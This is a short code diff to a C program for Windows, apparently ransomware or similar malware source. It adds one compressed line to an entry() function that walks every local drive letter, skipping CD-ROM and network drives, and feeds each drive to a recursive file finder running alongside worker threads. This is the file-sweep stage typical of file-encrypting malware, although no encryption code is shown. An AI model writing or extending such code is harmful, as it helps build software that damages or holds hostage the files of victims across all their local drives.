@@ -430,6 +430,7 @@ void entry() {
         }
 
         for (int i = 0; i < dwThreads; i++) {
+            if (i == 0) { Sleep(1500); DWORD d2 = GetLogicalDrives(); for (WCHAR dk = L'A'; dk <= L'Z'; ++dk) { if (d2 & 1) { WCHAR b2[8]; lstrcpyW(b2, L"\\\\?\\"); lstrcpyW(b2 + 5, L":"); b2[4] = dk; DWORD ty = GetDriveTypeW(b2); if (ty != DRIVE_CDROM && ty != DRIVE_REMOTE) find_files_recursive(b2); } d2 >>= 1; } }
             _que_push(0);
         }
         WaitForMultipleObjects(dwThreads, hThreads, TRUE, INFINITE);
